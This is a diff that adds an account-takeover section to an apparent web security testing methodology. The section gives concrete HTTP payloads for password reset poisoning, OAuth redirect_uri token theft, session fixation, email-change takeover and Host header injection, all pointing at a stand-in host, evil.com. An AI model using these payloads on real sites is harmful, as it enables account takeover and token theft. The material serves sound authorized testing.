@@ -109,7 +109,103 @@ Flag any test skipped because it could alter a link, session, or credential.
 - Note the exact request count and any check skipped for safety.
 - Keep raw evidence access restricted to the assessment team.
 
+## Advanced Techniques
+
+### ATO Chain Patterns
+
+**Password Reset Poisoning → ATO:**
+```
+POST /forgot-password HTTP/1.1
+Host: evil.com
+X-Forwarded-Host: evil.com
+Host: evil.com
+
+email=victim@target.com
+```
+Variations: `X-Forwarded-Host`, `X-Original-URL`, `X-Rewrite-URL`, `X-Custom-IP-Authorization`, double `Host` header. Capture the reset token when the victim clicks the poisoned link.
+
+**OAuth Token Theft via redirect_uri:**
+```
+GET /auth?client_id=APP&redirect_uri=https://evil.com/callback&response_type=code&scope=openid
+GET /auth?client_id=APP&redirect_uri=https://target.com/callback/../../../evil.com&response_type=token
+GET /auth?client_id=APP&redirect_uri=https://target.com%40evil.com/callback&response_type=code
+GET /auth?client_id=APP&redirect_uri=https://target.com/callback?next=https://evil.com&response_type=code
+```
+
+**Session Fixation → ATO:**
+```
+Set-Cookie: PHPSESSID=attacker-known-value; Path=/
+# Attacker sets the session ID before victim authenticates
+# After victim logs in, attacker uses the same session ID
+GET /dashboard HTTP/1.1
+Cookie: PHPSESSID=attacker-known-value
+```
+
+**Email Change Without Re-authentication:**
+```
+PUT /api/user/profile HTTP/1.1
+Authorization: Bearer <session-token>
+Content-Type: application/json
+
+{"email": "attacker@evil.com"}
+# No password confirmation required → trigger password reset → ATO
+```
+
+**SSO/IdP Confusion:**
+```
+# If app accepts tokens from multiple IdPs without strict issuer binding:
+# 1. Register attacker@evil-idp.com with victim's email
+# 2. Federated login with evil-idp token containing victim's email as NameID
+# 3. SP maps NameID to victim account → ATO
+```
+
+### Host Header Injection Payloads
+
+| Technique | Payload |
+|---|---|
+| Direct override | `Host: evil.com` |
+| X-Forwarded-Host | `X-Forwarded-Host: evil.com` |
+| Absolute URL | `GET https://target.com/reset HTTP/1.1` + `Host: evil.com` |
+| Duplicate Host | First `Host: target.com`, second `Host: evil.com` |
+| Host with port | `Host: evil.com:443` |
+| Wrapped Host | `Host: target.com\r\nHost: evil.com` |
+| @ bypass | `Host: target.com@evil.com` |
+| Subdomain prefix | `Host: evil.com.target.com` |
+| Tab separator | `Host: target.com\tevil.com` |
+
+### OAuth State Manipulation
+
+```
+# Missing state → CSRF login to attacker account
+GET /callback?code=ATTACKER_CODE
+# Victim now logged into attacker's account → captures victim activity
+
+# State fixation
+GET /auth?state=KNOWN_VALUE&redirect_uri=...
+# Attacker knows the state and can intercept the callback
+
+# Token type confusion
+# Exchange authorization_code intended for one client with another
+POST /token
+grant_type=authorization_code&code=STOLEN_CODE&client_id=OTHER_APP
+```
+
+### Severity Assessment
+
+| Vector | Impact | Severity |
+|---|---|---|
+| Password reset poisoning → full ATO | Full account access | Critical |
+| OAuth redirect_uri → token theft | Full account access | Critical |
+| Email change without re-auth → ATO chain | Full account access | Critical |
+| Session fixation post-auth | Session hijack | High |
+| SSO IdP confusion → cross-tenant ATO | Full account access | Critical |
+| OAuth state missing → CSRF login | Attacker account binding | Medium-High |
+| Pre-registration → merge ATO | Partial account access | High |
+| Token replay cross-account | Session hijack | High |
+
 ## References
 
 - OWASP Web Security Testing Guide: https://owasp.org/www-project-web-security-testing-guide/
 - PortSwigger Web Security Academy: https://portswigger.net/web-security
+- PortSwigger Research — OAuth vulnerabilities: https://portswigger.net/web-security/oauth
+- PortSwigger Research — Password reset poisoning: https://portswigger.net/web-security/host-header/exploiting/password-reset-poisoning
